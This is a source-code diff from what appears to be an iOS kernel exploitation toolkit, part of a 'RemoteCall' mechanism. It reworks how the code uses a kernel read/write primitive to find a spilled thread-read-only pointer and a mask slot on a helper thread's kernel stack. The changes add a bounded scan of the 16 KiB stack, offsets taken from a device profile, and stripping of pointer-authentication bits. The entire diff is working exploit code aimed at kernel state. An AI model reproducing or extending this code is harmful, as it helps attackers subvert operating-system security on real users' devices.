@@ -102,7 +102,7 @@ static BOOL RCIOStatus(int status, NSError** error, NSString* operation) {
 
 BOOL RCDuoWorkerIOConnect(RCDuoWorkerIO* io, NSError** error) {
     if (!io || io->state || !krw_duo_remotecall_milestone_is_supported() || !krw_is_ready()) {
-        if (error) *error = RCIOError(4, @"Duo KRW layout is not ready");
+        if (error) *error = RCIOError(4, @"RemoteCall KRW layout is not ready");
         return NO;
     }
     RCIOState* state = calloc(1, sizeof(*state));
@@ -227,36 +227,62 @@ static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernel
     uint64_t rawFP = 0;
     if (!RCIOWorkerRead64(savedState + o->arm_kernel_saved_state_sp - 0x10, &rawFP)) return NO;
     uint64_t fp = RCDemoPointerForAccess(rawFP);
+    uint64_t spill = 0;
     for (unsigned frame = 0; frame < 16; ++frame) {
         if (!RCDemoKernelPointer(fp) || fp <= kernelSP || fp - kernelSP > 0x4000) break;
-        uint64_t spill = fp - 0x48;
         uint64_t value = 0;
-        if (!RCIOWorkerRead64(spill, &value)) return NO;
-        if (value == dummyTro) {
-            uint64_t foundMask = 0;
-            unsigned matches = 0;
-            for (int32_t delta = -0x20; delta <= 0x20; delta += 8) {
-                uint64_t address = spill + delta;
-                if (address == spill) continue;
-                uint64_t candidate = 0;
-                if (!RCIOWorkerRead64(address, &candidate)) return NO;
-                if (candidate == masks) {
-                    foundMask = address;
-                    ++matches;
-                }
-            }
-            if (matches != 1) return NO;
-            *troSlot = spill;
-            *maskSlot = foundMask;
-            return YES;
-        }
+        uint64_t candidate = fp + (int32_t)o->tro_spill_from_fp;
+        if (!RCIOWorkerRead64(candidate, &value)) return NO;
+        if (RCDemoPointerForAccess(value) == dummyTro) spill = candidate;
+        if (spill) break;
         uint64_t previous = 0;
         if (!RCIOWorkerRead64(fp, &previous)) return NO;
         uint64_t next = RCDemoPointerForAccess(previous);
         if (next <= fp) break;
         fp = next;
     }
-    return NO;
+
+    if (!spill) {
+        // The helper owns one 16 KiB kernel stack. Search only from its saved
+        // stack pointer to that allocation's end, then use the exact return
+        // address and frame-relative spill from the active device profile.
+        uint64_t end = (savedState & ~UINT64_C(0x3fff)) + 0x4000;
+        size_t size = end > kernelSP ? (size_t)(end - kernelSP) : 0;
+        uint8_t* bytes = size >= 0x80 && size <= 0x4000 ? malloc(size) : NULL;
+        if (!bytes || krw_kreadbuf(kernelSP, bytes, size) != KRWStatusOK) {
+            free(bytes);
+            return NO;
+        }
+        for (size_t offset = 8; offset + 8 <= size; offset += 8) {
+            uint64_t value = 0;
+            memcpy(&value, bytes + offset, sizeof(value));
+            if (RCDemoPointerForAccess(value) != o->tro_lock_return) continue;
+            uint64_t candidate = kernelSP + offset - 8 + (int32_t)o->tro_spill_from_fp;
+            if (candidate < kernelSP || candidate + 8 > end) continue;
+            memcpy(&value, bytes + candidate - kernelSP, sizeof(value));
+            if (RCDemoPointerForAccess(value) == dummyTro) {
+                if (spill) {
+                    spill = 0;
+                    break;
+                }
+                spill = candidate;
+            }
+        }
+        free(bytes);
+    }
+    if (!spill) return NO;
+
+    unsigned matches = 0;
+    for (int32_t delta = -0x20; delta <= 0x20; delta += 8) {
+        uint64_t candidate = 0;
+        if (delta && !RCIOWorkerRead64(spill + delta, &candidate)) return NO;
+        if (delta && candidate == masks) {
+            *maskSlot = spill + delta;
+            ++matches;
+        }
+    }
+    *troSlot = spill;
+    return matches == 1;
 }
 
 static int RCIOWorkerRestorePostWake(const RCDuoTROPostWakePlan* postWake) {
@@ -343,7 +369,7 @@ static void* RCIOWorkerTROScript(void* rawState) {
     if (!RCDemoKernelPointer(result.kernelSP)) goto release_mutex;
     result.phase = 3;
     if (!RCIOWorkerFindTROStackSignature(kstack, result.kernelSP, plan.dummyTro, plan.masks, &result.troSlot, &maskSlot) || !RCIOWorkerRead64(result.troSlot, &result.savedTro) ||
-        !RCIOWorkerRead64(maskSlot, &result.savedMask) || result.savedTro != plan.dummyTro || result.savedMask != plan.masks) {
+        !RCIOWorkerRead64(maskSlot, &result.savedMask) || RCDemoPointerForAccess(result.savedTro) != plan.dummyTro || result.savedMask != plan.masks) {
         goto release_mutex;
     }
     result.phase = 4;
